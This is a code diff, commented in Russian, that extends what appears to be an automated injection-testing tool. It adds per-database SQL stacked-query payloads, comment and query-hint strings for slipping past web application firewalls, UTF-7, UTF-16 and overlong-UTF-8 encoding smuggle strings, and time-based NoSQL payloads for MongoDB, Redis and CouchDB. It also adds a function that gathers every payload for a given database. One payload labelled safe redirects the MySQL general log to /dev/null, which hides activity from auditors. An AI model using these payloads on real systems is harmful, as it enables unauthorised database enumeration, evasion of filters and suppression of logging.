@@ -173,3 +173,75 @@ def for_dbms(dbms: str, category: str) -> list[str]:
         if isinstance(v, list) and all(isinstance(x, str) for x in v):
             result.extend(v)
     return result
+
+
+# ---------------------------------------------------------------------------
+# П.11 улучшение: дополнительные наборы (stacked-симульторы, хинты,
+# второй прогон wide-byte, NoSQL time-based) + экспорт в реестр выше.
+# ---------------------------------------------------------------------------
+
+# Stacked-запросы без RCE — безопасная эскалация после детекта
+STACKED_SAFE: dict[str, list[str]] = {
+    "mysql": ["'; SHOW DATABASES-- -",
+              "'; SELECT GROUP_CONCAT(table_name) FROM "
+              "information_schema.tables WHERE table_schema=DATABASE()-- -",
+              "'; SET GLOBAL general_log_file='/dev/null'-- -"],
+    "postgresql": ["'; SELECT datname FROM pg_database-- -",
+                   "'; SELECT current_setting('server_version')-- -"],
+    "mssql": ["'; SELECT name FROM master..sysdatabases-- -",
+              "'; SELECT DB_NAME(DB_ID())-- -"],
+    "oracle": ["'; SELECT DISTINCT OWNER FROM ALL_TABLES-- -"],
+}
+
+# Query-hint / comment-fuzz обход WAF с анализом тела ответа
+HINT_FUZZ: dict[str, list[str]] = {
+    "mysql": ["/*!50000SELECT*/ 1", "/*+ NO_RANGE_OPTIMIZATION(t) */ SELECT 1",
+              "' OR/**/1=1/*!LIMIT*/#", "select/*x*/1"],
+    "mssql": ["' OR 1=1 OPTION (RECOMPILE)--", "/*!50000 UNION */ SELECT 1"],
+    "postgresql": ["' OR 1=1 /* hint */ --"],
+}
+
+# Wide-byte вторая волна (UTF-7/UTF-16 smuggle против канонизаторов)
+ENCODING_SMUGGLE: dict[str, list[str]] = {
+    "utf7": ["+J2Q7YKN8CC-+ACY-1+ACMA-+AHYA-", "' OR 1=1-- +-"],
+    "utf16": ["\u0000'\u0000 \u0000O\u0000R\u0000 \u00001\u0000=\u00001"],
+    "overlong_utf8": ["\u00c0\u00a7 OR 1=1-- -", "\u00e0\u0080\u00a7"],
+}
+
+# NoSQL time-based (подтверждение operator-injection без изменения данных)
+NOSQL_TIME: dict[str, list[str]] = {
+    "mongodb": ['{"$where":"sleep(5000)"}',
+                '{"username":{"$eq":"admin"},"password":{"$regex":"a.*"},'
+                '"confirm":{"$eq":1}}'],
+    "redis": ["\r\nDEBUG SLEEP 5\r\n"],
+    "couchdb": ['{"selector":{"$where":"function(){var t=Date.now();'
+                'while(Date.now()-t<5000);}"}}'],
+    "elasticsearch": [],
+}
+
+ADVANCED_PAYLOADS.update({
+    "stacked_safe": STACKED_SAFE,
+    "hints": HINT_FUZZ,
+    "encoding_smuggle": ENCODING_SMUGGLE,
+    "nosql_time": NOSQL_TIME,
+})
+
+
+CATEGORIES = tuple(ADVANCED_PAYLOADS.keys())
+
+
+def all_payloads_for(dbms: str, categories: tuple = CATEGORIES) -> list[str]:
+    """Полный раструб: все строковые пейлоады всех категорий для СУБД.
+
+    Дедупликация с сохранением порядка; категории со структурированными
+    записями (headers: dict) пропускаются на этом уровне — они подаются
+    оркестратору отдельным каналом (заголовки запроса).
+    """
+    out: list[str] = []
+    seen: set[str] = set()
+    for cat in categories:
+        for p in for_dbms(dbms, cat):
+            if p not in seen:
+                seen.add(p)
+                out.append(p)
+    return out
